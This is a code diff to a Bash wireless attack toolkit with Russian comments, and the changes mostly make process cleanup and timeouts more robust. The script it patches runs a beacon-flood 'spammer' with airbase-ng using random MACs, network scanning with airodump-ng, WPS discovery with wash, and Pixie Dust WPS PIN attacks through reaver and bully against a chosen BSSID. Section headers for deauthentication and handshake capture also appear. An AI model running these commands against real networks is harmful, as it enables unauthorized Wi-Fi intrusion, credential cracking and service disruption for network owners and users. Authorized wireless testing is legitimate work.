@@ -16,6 +16,12 @@ cleanup_children() {
                 kill -TERM "$pid" 2>/dev/null || true
             fi
         done
+        sleep 0.4
+        for pid in "${CHILD_PIDS[@]}"; do
+            if kill -0 "$pid" 2>/dev/null; then
+                kill -KILL "$pid" 2>/dev/null || true
+            fi
+        done
         wait 2>/dev/null || true
         CHILD_PIDS=()
     fi
@@ -98,11 +104,15 @@ spammer() {
             $((RANDOM % 256)) $((RANDOM % 256)) $((RANDOM % 256)) $((RANDOM % 256)) $((RANDOM % 256)))
         rand_ch=$((RANDOM % 11 + 1))
 
-        airbase-ng -a "$rand_mac" -e "$name-$i" -c "$rand_ch" "$iface" >/dev/null 2>&1 &
+        airbase-ng -a "$rand_mac" -e "$name-$i" -c "$rand_ch" "$iface" </dev/null >/dev/null 2>&1 &
         CHILD_PIDS+=("$!")
     done
 
-    wait
+    wait || true
+    pkill -TERM -f "airbase-ng.*$iface" 2>/dev/null || true
+    sleep 0.3
+    pkill -KILL -f "airbase-ng.*$iface" 2>/dev/null || true
+    echo "[+] Генерация тестовых сетей остановлена (клиенты могут кэшировать SSID ~30-60с)."
 }
 
 # Отправка кадров деаутентификации (broadcast или конкретному клиенту)
@@ -181,8 +191,8 @@ net_scan() {
     require_cmd airodump-ng || return 1
 
     echo "[*] Сканирование Wi-Fi сетей на $iface ($duration сек, диапазон: $band)..."
-    timeout --signal=INT "${duration}s" \
-        airodump-ng --band "$band" --output-format csv --write-interval 1 -w "$output_prefix" "$iface" >/dev/null 2>&1 || true
+    timeout --kill-after=2s --signal=INT "${duration}s" \
+        airodump-ng --band "$band" --output-format csv --write-interval 1 -w "$output_prefix" "$iface" </dev/null >/dev/null 2>&1 || true
 }
 
 # Целевой захват 4-way Handshake через airodump-ng по BSSID и каналу
@@ -325,7 +335,11 @@ wps_scan() {
     fi
 
     echo "[*] Поиск сетей с WPS на $iface ($duration сек)..." >&2
-    timeout --signal=INT "${duration}s" wash "${args[@]}" || true
+    if command -v stdbuf >/dev/null 2>&1; then
+        timeout --kill-after=2s --signal=INT "${duration}s" stdbuf -oL wash "${args[@]}" </dev/null || true
+    else
+        timeout --kill-after=2s --signal=INT "${duration}s" wash "${args[@]}" </dev/null || true
+    fi
 }
 
 # Автоматическая проверка уязвимости WPS Pixie Dust через reaver или bully
@@ -361,11 +375,11 @@ pixie_check() {
     if [ "$tool" = "reaver" ]; then
         require_cmd reaver || return 1
         echo "[*] Проверка Pixie Dust (reaver -K 1) для $bssid на канале $channel (таймаут ${timeout_sec}с)..."
-        timeout --signal=INT "${timeout_sec}s" reaver -i "$iface" -b "$bssid" -c "$channel" -K 1 -vv -N || true
+        timeout --kill-after=2s --signal=INT "${timeout_sec}s" reaver -i "$iface" -b "$bssid" -c "$channel" -K 1 -vv -N </dev/null || true
     elif [ "$tool" = "bully" ]; then
         require_cmd bully || return 1
         echo "[*] Проверка Pixie Dust (bully -d) для $bssid на канале $channel (таймаут ${timeout_sec}с)..."
-        timeout --signal=INT "${timeout_sec}s" bully "$iface" -b "$bssid" -c "$channel" -d -v 3 || true
+        timeout --kill-after=2s --signal=INT "${timeout_sec}s" bully "$iface" -b "$bssid" -c "$channel" -d -v 3 </dev/null || true
     else
         echo "[!] Неизвестный инструмент Pixie Dust: '$tool' (ожидается auto, reaver или bully)." >&2
         return 2
